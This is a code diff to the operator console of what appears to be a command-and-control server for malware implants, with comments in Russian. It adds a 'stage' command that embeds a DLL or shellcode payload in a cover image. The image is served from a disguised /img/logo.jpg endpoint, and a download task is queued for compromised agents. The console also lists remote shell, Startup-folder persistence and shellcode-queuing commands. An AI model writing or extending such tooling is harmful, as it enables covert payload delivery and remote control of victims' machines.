@@ -4,10 +4,12 @@ import (
 	"bufio"
 	"encoding/json"
 	"fmt"
+	"io"
 	"log"
 	"net"
 	"os"
 	"os/signal"
+	"path/filepath"
 	"strconv"
 	"strings"
 	"sync"
@@ -17,6 +19,7 @@ import (
 	"server/db"
 	"server/listeners"
 	"server/notify"
+	"server/stage"
 	"server/tasks"
 )
 
@@ -235,6 +238,8 @@ func (c *console) execute(args []string) bool {
 		c.shellCmd(args)
 	case "persist":
 		c.persistCmd(args)
+	case "stage":
+		c.stageCmd(args)
 	case "results":
 		c.resultsCmd(args)
 	case "clearDB":
@@ -272,6 +277,11 @@ func (c *console) printHelp() {
 	b.WriteString(line("list", "list all agents"))
 	b.WriteString(line("shell <id>", "interactive shell session (over HTTPS)"))
 	b.WriteString(line("persist <id> <exe_path>", "add .lnk to Startup folder (persistence)"))
+	b.WriteString(line("stage info", "show staging image status"))
+	b.WriteString(line("stage payload <file>", "set staging payload (DLL/shellcode)"))
+	b.WriteString(line("stage cover <file>", "set cover image (JPEG/PNG)"))
+	b.WriteString(line("stage build", "rebuild the staging image now"))
+	b.WriteString(line("stage deploy <id>", "queue a stage_url task for an agent"))
 	b.WriteString(line("task <id> shell start|read|stop", "shell lifecycle"))
 	b.WriteString(line("task <id> shell exec <command>", "run a command in the shell"))
 	b.WriteString(line("task <id> shellcode <file>", "queue a shellcode file"))
@@ -533,6 +543,169 @@ func (c *console) persistCmd(args []string) {
 		return
 	}
 	c.Success("persistence queued for " + shortID(agentID) + " -> " + name)
+}
+
+// stageCmd управляет стейджингом: задаёт payload и cover-картинку,
+// пересобирает картинку с <<PAYLOAD>>-блобом и ставит агентам задачу
+// stage_url на эндпоинт этого сервера (/img/logo.jpg).
+func (c *console) stageCmd(args []string) {
+	if len(args) < 2 {
+		c.Error("usage: stage info | payload <file> | cover <file> | build | deploy <agent_id>")
+		return
+	}
+
+	switch args[1] {
+	case "info":
+		c.stageInfo()
+
+	case "payload":
+		if len(args) < 3 {
+			c.Error("usage: stage payload <file>")
+			return
+		}
+		if err := copyFileTo(args[2], stage.PayloadPath()); err != nil {
+			c.Error("copy payload: " + err.Error())
+			return
+		}
+		img, err := stage.Build()
+		if err != nil {
+			c.Error("payload set, but build failed: " + err.Error())
+			return
+		}
+		c.Success(fmt.Sprintf("payload set, image rebuilt (%d bytes) — %s", len(img), stage.OutputPath()))
+
+	case "cover":
+		if len(args) < 3 {
+			c.Error("usage: stage cover <file>")
+			return
+		}
+		if err := copyFileTo(args[2], stage.CoverPath()); err != nil {
+			c.Error("copy cover: " + err.Error())
+			return
+		}
+		img, err := stage.Build()
+		if err != nil {
+			c.Error("cover set, but build failed: " + err.Error())
+			return
+		}
+		c.Success(fmt.Sprintf("cover set, image rebuilt (%d bytes) — %s", len(img), stage.OutputPath()))
+
+	case "build":
+		img, err := stage.Build()
+		if err != nil {
+			c.Error("build: " + err.Error())
+			return
+		}
+		c.Success(fmt.Sprintf("image rebuilt (%d bytes) — %s", len(img), stage.OutputPath()))
+
+	case "deploy":
+		if len(args) < 3 {
+			c.Error("usage: stage deploy <agent_id>")
+			return
+		}
+		agentID, ok := resolveAgentID(args[2])
+		if !ok {
+			c.Error("agent not found: " + args[2])
+			return
+		}
+		url, err := stageURL()
+		if err != nil {
+			c.Error(err.Error())
+			return
+		}
+		if err := tasks.ImageDownloadWithUrl(agentID, url); err != nil {
+			c.Error("failed to queue stage task: " + err.Error())
+			return
+		}
+		c.Success("stage_url queued for " + shortID(agentID) + " -> " + url)
+
+	default:
+		c.Error("unknown stage subcommand: " + args[1])
+	}
+}
+
+func (c *console) stageInfo() {
+	var b strings.Builder
+	b.WriteString(colBold + colCyan + "staging" + colReset + "\n")
+	b.WriteString("  dir:      " + stage.Dir() + "\n")
+	b.WriteString("  cover:    " + stage.CoverPath())
+	if _, err := os.Stat(stage.CoverPath()); err != nil {
+		b.WriteString("  (auto)")
+	}
+	b.WriteString("\n")
+	b.WriteString("  payload:  " + stage.PayloadPath())
+	if _, err := os.Stat(stage.PayloadPath()); err != nil {
+		b.WriteString("  " + colRed + "(not set)" + colReset)
+	} else if fi, err := os.Stat(stage.PayloadPath()); err == nil {
+		b.WriteString(fmt.Sprintf("  (%d bytes)", fi.Size()))
+	}
+	b.WriteString("\n")
+	b.WriteString("  output:   " + stage.OutputPath())
+	if fi, err := os.Stat(stage.OutputPath()); err == nil {
+		b.WriteString(fmt.Sprintf("  (%d bytes)", fi.Size()))
+	}
+	b.WriteString("\n")
+
+	if url, err := stageURL(); err == nil {
+		b.WriteString("  endpoint: " + colGreen + url + colReset + "\n")
+	} else {
+		b.WriteString("  endpoint: " + colRed + err.Error() + colReset + "\n")
+	}
+	c.out(b.String())
+}
+
+// stageURL собирает URL стейджинг-эндпоинта по активному listener'у.
+func stageURL() (string, error) {
+	ls, err := db.ListenerList()
+	if err != nil {
+		return "", fmt.Errorf("listener list: %w", err)
+	}
+	var candidates []*db.Listener
+	for i := range ls {
+		if ls[i].Status == "active" {
+			candidates = append(candidates, &ls[i])
+		}
+	}
+	if len(candidates) == 0 {
+		return "", fmt.Errorf("no active listener — start one first")
+	}
+	// предпочитаем https
+	l := candidates[0]
+	for _, cand := range candidates {
+		if cand.Protocol == "https" {
+			l = cand
+			break
+		}
+	}
+	scheme := l.Protocol
+	if scheme != "https" && scheme != "http" {
+		scheme = "https"
+	}
+	return fmt.Sprintf("%s://%s:%d/img/logo.jpg", scheme, l.Host, l.Port), nil
+}
+
+// copyFileTo копирует файл в destination (для stage payload/cover).
+func copyFileTo(src, dst string) error {
+	in, err := os.Open(src)
+	if err != nil {
+		return fmt.Errorf("open %s: %w", src, err)
+	}
+	defer in.Close()
+
+	if err := os.MkdirAll(filepath.Dir(dst), 0o755); err != nil {
+		return fmt.Errorf("create dir: %w", err)
+	}
+
+	out, err := os.Create(dst)
+	if err != nil {
+		return fmt.Errorf("create %s: %w", dst, err)
+	}
+	defer out.Close()
+
+	if _, err := io.Copy(out, in); err != nil {
+		return fmt.Errorf("copy: %w", err)
+	}
+	return nil
 }
 
 func (c *console) listenerCmd(args []string) {
